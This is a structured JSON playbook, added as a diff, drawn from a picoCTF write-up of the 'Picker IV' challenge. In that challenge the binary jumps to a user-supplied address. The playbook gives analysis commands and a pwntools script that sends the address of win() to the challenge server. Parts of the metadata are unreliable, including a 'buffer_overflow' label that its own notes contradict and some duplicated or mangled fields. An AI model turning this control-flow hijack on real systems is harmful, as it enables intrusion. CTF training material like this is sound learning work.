@@ -1,0 +1,268 @@
+{
+  "id": "razeini-ctf-writeups-22f08ea2cabc",
+  "technique_id": "TECH-6AFF61531450313C",
+  "name": "Picker IV",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "picoCTF informational",
+  "difficulty": "medium",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python",
+    ".NET"
+  ],
+  "description": "The binary prompts the user for a memory address in hexadecimal, converts it into a function pointer, and jumps to it, executing whatever code resides at that location.",
+  "concept": "File type The binary is not stripped, so its symbol table is intact:",
+  "objective": "Reproduce the documented solution for Picker IV and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Analysis",
+    "Analysis (command 2)",
+    "Mitigations & Binary Protections",
+    "Exploit Script (`solve.py`)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "0x{...}"
+  },
+  "lessons_learned": [
+    "Unstripped binaries expose their symbol table, making sensitive functions such as win() easy to locate with nm or pwntools.ELF.",
+    "Automating exploitation with pwntools produces reliable, repeatable results compared to manually extracting and pasting addresses via netcat.",
+    "Allowing user-controlled input to become a jump target is arbitrary code execution by design, requiring no memory corruption.",
+    "Function Pointer Hijacking: Arbitrary control over a function pointer (void (*func)() in C) completely bypasses traditional stack protections (like Canaries or NX) since control flow is handed directly to user-supplied memory addresses.",
+    "PIE Impact on Symbol Resolution: If PIE were enabled, static symbol extraction via elf.symbols['win'] would only give an offset rather than an absolute address, requiring a memory leak (like a format string vulnerability) to calculate the runtime base address."
+  ],
+  "source": {
+    "repository": "RazEini/ctf-writeups",
+    "url": "https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/Picker_IV/README.md",
+    "author": "RazEini",
+    "license": "MIT",
+    "path": "picoCTF/Binary_Exploitation/Picker_IV/README.md",
+    "commit": "3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40",
+    "retrieved_at": "2026-11-25T16:42:05.138087+00:00",
+    "content_sha256": "dc15142436ab5171e8990e2a59bceaed75f0b00a5bb7b7a86401d8d3025f549a",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "playbook_sha256": "0bd458afc1c81460d6c8956b22e62fb675ca2bf9870064c6e487b782008f37de",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 5,
+      "passed": 5,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/Picker_IV/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/Picker_IV/README.md"
+  ],
+  "source_repository": "RazEini/ctf-writeups",
+  "author": "RazEini",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/5 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T16:42:05.138113+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Picker IV",
+      "buffer_overflow",
+      "picoCTF informational"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "analysis",
+      "phase": "analysis",
+      "title": "Analysis",
+      "action": "File type The binary is not stripped, so its symbol table is intact:",
+      "purpose": "",
+      "precondition": "",
+      "command": "file picker-IV",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "picker-IV: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, not stripped\n...\n000000000040129e T win",
+      "next_step": "Mitigations & Binary Protections",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "analysis-command-2",
+      "phase": "analysis",
+      "title": "Analysis (command 2)",
+      "action": "File type The binary is not stripped, so its symbol table is intact:",
+      "purpose": "",
+      "precondition": "",
+      "command": "nm picker-IV | grep win",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "picker-IV: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, not stripped\n...\n000000000040129e T win",
+      "next_step": "Mitigations & Binary Protections",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mitigations-binary-protections",
+      "phase": "analysis",
+      "title": "Mitigations & Binary Protections",
+      "action": "Note on PIE: The absence of PIE (Position Independent Executable) is the key protection that allows the address of win() to remain fixed in memory (0x40129e) across every run, making a direct, static jump possible.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./picker-IV\ngef> checksec\n[+] checksec for './picker-IV'\nCanary        : ✔  # Enabled (but irrelevant, no buffer overflow needed)\nNX            : ✔  # Non-Executable stack\nPIE           : ✘  # Position Independent Executable disabled -> Static win() address (0x40129e)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit Script (`solve.py`)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`)",
+      "action": "Perform the documented Exploit Script (`solve.py`) step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\n# Load ELF binary\nelf = ELF('./picker-IV')\nwin_addr = hex(elf.symbols['win'])[2:]  # Strip '0x' prefix\n\nlog.info(f\"Target 'win' address: <REDACTED_FLAG>\")\n\n# Allows running locally ($ python3 solve.py LOCAL) or remotely ($ python3 solve.py)\nif args.LOCAL:\n    r = process('./picker-IV')\nelse:\n    r = remote('saturn.picoctf.net', 50939)\n\nr.recvuntil(b\"excluding '0x': \")\nr.sendline(win_addr.encode())\n\nprint(r.recvall().decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py-command-2",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`) (command 2)",
+      "action": "Perform the documented Exploit Script (`solve.py`) step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Run against remote server\npython3 solve.py\n\n# Run locally\npython3 solve.py LOCAL",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "analysis",
+      "phase": "analysis",
+      "title": "Analysis",
+      "action": "File type The binary is not stripped, so its symbol table is intact:",
+      "purpose": "",
+      "precondition": "",
+      "command": "file picker-IV",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "picker-IV: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, not stripped\n...\n000000000040129e T win",
+      "next_step": "Mitigations & Binary Protections",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "analysis-command-2",
+      "phase": "analysis",
+      "title": "Analysis (command 2)",
+      "action": "File type The binary is not stripped, so its symbol table is intact:",
+      "purpose": "",
+      "precondition": "",
+      "command": "nm picker-IV | grep win",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "picker-IV: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, not stripped\n...\n000000000040129e T win",
+      "next_step": "Mitigations & Binary Protections",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mitigations-binary-protections",
+      "phase": "analysis",
+      "title": "Mitigations & Binary Protections",
+      "action": "Note on PIE: The absence of PIE (Position Independent Executable) is the key protection that allows the address of win() to remain fixed in memory (0x40129e) across every run, making a direct, static jump possible.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./picker-IV\ngef> checksec\n[+] checksec for './picker-IV'\nCanary        : ✔  # Enabled (but irrelevant, no buffer overflow needed)\nNX            : ✔  # Non-Executable stack\nPIE           : ✘  # Position Independent Executable disabled -> Static win() address (0x40129e)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit Script (`solve.py`)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`)",
+      "action": "Perform the documented Exploit Script (`solve.py`) step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\n# Load ELF binary\nelf = ELF('./picker-IV')\nwin_addr = hex(elf.symbols['win'])[2:]  # Strip '0x' prefix\n\nlog.info(f\"Target 'win' address: <REDACTED_FLAG>\")\n\n# Allows running locally ($ python3 solve.py LOCAL) or remotely ($ python3 solve.py)\nif args.LOCAL:\n    r = process('./picker-IV')\nelse:\n    r = remote('saturn.picoctf.net', 50939)\n\nr.recvuntil(b\"excluding '0x': \")\nr.sendline(win_addr.encode())\n\nprint(r.recvall().decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py-command-2",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`) (command 2)",
+      "action": "Perform the documented Exploit Script (`solve.py`) step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Run against remote server\npython3 solve.py\n\n# Run locally\npython3 solve.py LOCAL",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "pwntools",
+    "gdb",
+    "checksec",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T16:42:05.317958+00:00",
+  "updated_at": "2026-11-25T16:42:05.317973+00:00"
+}
